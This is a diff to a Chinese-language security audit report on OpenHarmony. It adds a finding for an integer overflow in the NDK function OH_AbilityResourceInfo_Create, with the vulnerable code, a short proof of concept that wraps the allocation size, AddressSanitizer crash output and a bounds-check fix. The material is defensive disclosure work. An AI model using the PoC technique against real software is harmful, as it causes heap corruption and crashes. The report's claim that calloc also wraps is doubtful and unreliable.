@@ -75,6 +75,7 @@
 | 24 | bundle_cj_ffi_null_cstr | 新发现 | CWE-476 | foundation/bundlemanager/bundle_framework | 模式族 P12 全树扫描 → 逐入口核验 | Medium (5.5) | ✅ 真库 |
 | 25 | rdb_cj_blob_null_head | 新发现 | CWE-476 | foundation/distributeddatamgr/relational_store | 稀有模式 P1_null_len → 逐层追可达性 | Medium (5.5) | 源级（CJ 库未构建） |
 | 26 | installd_copydir_dest_symlink | 新发现 | CWE-59 / CWE-367 | foundation/bundlemanager/bundle_framework | P11 特权路径模式 → 人工核读 | High (7.0) | 源级（root 守护进程，无法隔离驱动） |
+| 27 | bundle_ndk_resourceinfo_int_overflow | 新发现 | CWE-190 / CWE-787 | foundation/bundlemanager/bundle_framework | P7_alloc_overflow（全树 4 处）→ 逐处核读 | Medium (5.5) | ✅ 重建库（ASan） |
 
 ## cjson_merge_alias
 
@@ -4144,6 +4145,94 @@ if (CopyFile(curPath, destPath)) {              // ① ofstream 打开目的路�
 - L4486 使用 `fchownat(..., AT_SYMLINK_NOFOLLOW)`。
 
 建议 `CopyFile` 改用 `open(dest, O_CREAT|O_TRUNC|O_WRONLY|O_NOFOLLOW)` 后对 fd 写，`ChangeFileAttr`/`chmod` 改为对已打开的 fd 调 `fchown`/`fchmod`；或在拷贝前用 `fstatat(AT_SYMLINK_NOFOLLOW)` 拒绝目的路径上的链接。
+
+---
+
+## bundle_ndk_resourceinfo_int_overflow
+
+### 1. 源码位置与内容
+
+| 项目 | 值 |
+|---|---|
+| 组件 | foundation/bundlemanager/bundle_framework |
+| 源码文件 | interfaces/kits/native/bundle/src/ability_resource_info.cpp |
+| 关键行号 | `OH_AbilityResourceInfo_Create` 第 144-160 行；分配在 L151，写入在 L157 |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-190（整数溢出）/ CWE-787（堆越界写） |
+| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
+| 评级依据 | 公开 NDK 接口，尺寸参数完全可控；但执行在调用方自身进程内，影响限于该进程 |
+
+```c
+OH_NativeBundle_AbilityResourceInfo* OH_AbilityResourceInfo_Create(size_t elementSize)
+{
+    if (elementSize == 0) {                     // 只拦了 0
+        return nullptr;
+    }
+    OH_NativeBundle_AbilityResourceInfo* p = static_cast<OH_NativeBundle_AbilityResourceInfo*>(
+        malloc(elementSize * sizeof(OH_NativeBundle_AbilityResourceInfo)));   // 乘积可回绕
+    ...
+    ResetResourceInfo(p, elementSize);          // 按 elementSize 个元素写入
+    return p;
+}
+```
+
+### 2. 漏洞详细描述
+
+`elementSize` 是公开 NDK 接口（`@since 21`）的参数，调用方完全可控，代码只校验了它不等于 0，**没有上界检查**。
+
+乘积在 `size_t` 上回绕后可能小于一个元素，`malloc` 返回一块远小于所需的内存，而 `ResetResourceInfo` 仍按 `elementSize` 个元素逐项写入——立即越界。
+
+`ResetResourceInfo` 每个元素写 7 个字段：
+
+```c
+for (size_t i = 0; i < count; ++i) {
+    resourceInfo[i].appIndex = 0;
+    resourceInfo[i].isDefaultApp = false;
+    resourceInfo[i].bundleName = nullptr;   // 以下 5 个指针
+    ...
+}
+```
+
+### 3. PoC 源代码
+
+```c
+size_t elem = OH_NativeBundle_GetSize();          // 本环境为 48
+size_t count = (SIZE_MAX / elem) + 1;             // 乘积回绕到 32
+OH_NativeBundle_AbilityResourceInfo *p = OH_AbilityResourceInfo_Create(count);
+```
+
+完整客户端见 `cases/bundle_ndk_resourceinfo_int_overflow/poc.c`。
+
+**运行结果（2026-12-14，重建库 + ASan）**：
+
+```
+create : elemSize=48  count=384307168202282326  (count*elem mod 2^64 = 32)
+         ERROR: AddressSanitizer: heap-buffer-overflow
+         WRITE of size 40 at 0x603000000030（分配区仅 32 字节）
+         run_exit=134
+destroy: elemSize=48  count=1  (count*elem mod 2^64 = 48)
+         returned 0x604000000010，run_exit=0
+```
+
+崩溃点是 `ResetResourceInfo`（被编译器优化为 memset 内联）。对照组用正常尺寸调用，正常返回。
+
+### 4. 影响分析
+
+- **影响模块**：`bundle_framework` 的 NDK 接口层。
+- **影响功能**：AbilityResourceInfo 的创建。
+- **影响版本**：接口层校验缺失，master 检出即含该形态。
+- **严重程度**：Medium。接口在调用方自身进程内执行，可致该进程堆破坏与崩溃；不涉及跨进程或提权。
+
+### 5. 修复建议
+
+```c
+if (elementSize > SIZE_MAX / sizeof(OH_NativeBundle_AbilityResourceInfo)) {
+    APP_LOGE("elementSize too large");
+    return nullptr;
+}
+```
+
+改用 `calloc(elementSize, sizeof(T))` 并不能解决问题——`calloc` 同样会回绕，仍需显式的上界判断。
 
 ---
 
